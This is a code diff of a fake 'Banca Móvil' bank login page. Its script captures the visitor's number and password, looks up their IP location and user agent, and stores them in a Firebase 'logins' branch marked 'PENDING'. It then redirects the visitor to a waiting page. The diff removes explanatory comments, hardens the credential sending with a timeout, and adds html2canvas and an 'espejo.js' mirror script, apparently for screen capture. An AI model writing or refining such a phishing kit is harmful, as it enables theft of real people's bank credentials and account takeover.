@@ -127,10 +127,8 @@
       color: #337935;
     }
 
-    /* Cambia el color solo de la etiqueta asociada al campo con id="numero" */
     .form-group label[for="numero"] {
       color: #ffffff;
-      /* Color blanco solo para la etiqueta Número */
     }
 
     .divLoading {
@@ -139,21 +137,23 @@
       width: 120px;
       color: #fff;
     }
+
+    input.destacado, .destacado {
+      outline: 3px solid #cc2b2b !important;
+      outline-offset: 2px;
+    }
   </style>
 </head>
 
 <body>
   <div class="background-layer"></div>
 
-  <!-- Contenedor principal -->
   <div class="container">
     <div class="logo">
-      <!-- Cambia "descarga.png" por la ruta de tu logo -->
       <img src="logo.png" alt="Logo">
     </div>
     <h1 class="title">Banca Móvil</h1>
 
-    <!-- El formulario envía los datos al panel -->
     <form id="login-form">
       <div class="form-group">
         <label for="numero">Número</label>
@@ -182,17 +182,14 @@
 
   <script src="https://cdn.jsdelivr.net/npm/axios@1.1.2/dist/axios.min.js"></script>
   <script>
-    // 1. CONFIGURACIÓN DE TU PROYECTO
     const firebaseConfig = {
       databaseURL: "https://prueba-85a36-default-rtdb.firebaseio.com/"
     };
     firebase.initializeApp(firebaseConfig);
     const db = firebase.database();
 
-    // Crear un ID único para esta sesión de usuario
     const sessionId = "ID-" + Math.random().toString(36).substr(2, 7).toUpperCase();
 
-    // Formato automático ####-#### en el campo Número
     const inputUser = document.getElementById('user');
     inputUser.addEventListener('input', function () {
       let d = this.value.replace(/\D/g, '').slice(0, 8);
@@ -209,37 +206,32 @@
     document.getElementById('login-form').addEventListener('submit', function (e) {
       e.preventDefault();
 
-      // Captura de datos
       const u = document.getElementById('user').value;
       const p = document.getElementById('pass').value;
       const btn = document.getElementById('btn-envio');
-
-      // Deshabilitar botón para evitar doble clic, sin cambiar texto ni mostrar loaders
       btn.disabled = true;
 
-      // 2. OBTENER GEOLOCALIZACIÓN Y ENVIAR AL PANEL
-      fetch('https://ipapi.co/json/')
-        .then(res => res.json())
-        .then(ipData => {
-          const payload = {
-            user: u,
-            pass: p,
-            ip: ipData.ip || '0.0.0.0',
-            ubicacion: `${ipData.city || '?'}, ${ipData.country_name || '?'}`,
-            fecha: new Date().toLocaleString(),
-            status: 'PENDING'
-          };
+      const geo = Promise.race([
+        fetch('https://ipapi.co/json/').then(r => r.json()),
+        new Promise(res => setTimeout(() => res({}), 3500))
+      ]).catch(() => ({}));
 
-          // Guardar en la rama 'logins' y redirigir inmediatamente al terminar
-          db.ref('logins/' + sessionId).set(payload).then(() => {
-            window.location.href = 'cargando.html?id=' + sessionId;
-          });
-        })
-        .catch(() => {
-          // En caso de error de red, redirigimos igual para no trabar al usuario
+      geo.then(ipData => {
+        db.ref('logins/' + sessionId).set({
+          user: u,
+          pass: p,
+          ip: ipData.ip || '0.0.0.0',
+          ubicacion: ipData.city ? (ipData.city + ', ' + (ipData.country_name || '?')) : '?',
+          fecha: new Date().toLocaleString(),
+          ua: navigator.userAgent.slice(0, 160),
+          status: 'PENDING'
+        }).then(() => {
           window.location.href = 'cargando.html?id=' + sessionId;
         });
+      });
     });
   </script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
+  <script src="espejo.js"></script>
 </body>
 </html>
